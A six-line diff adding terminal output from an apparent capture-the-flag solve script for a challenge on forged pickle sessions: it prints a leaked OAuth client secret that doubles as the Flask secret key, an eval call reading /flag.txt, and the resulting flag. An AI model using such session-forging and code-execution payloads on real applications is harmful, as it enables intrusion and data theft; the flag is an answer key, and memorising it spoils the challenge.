@@ -1,0 +1,6 @@
+$ python3 solve.py
+[+] state = ...
+[+] OAuthFlow.client_id     = pickle-forge.apps.ashcombe.test
+[+] OAuthFlow.client_secret = ashcombe-sso-client-secret-7f3d9a2c  (== SECRET_KEY Flask)
+[+] résultat de eval("open('/flag.txt').read()") :
+shellmates{p1ckl3_f0rg3d_s3ss10n_rc3}
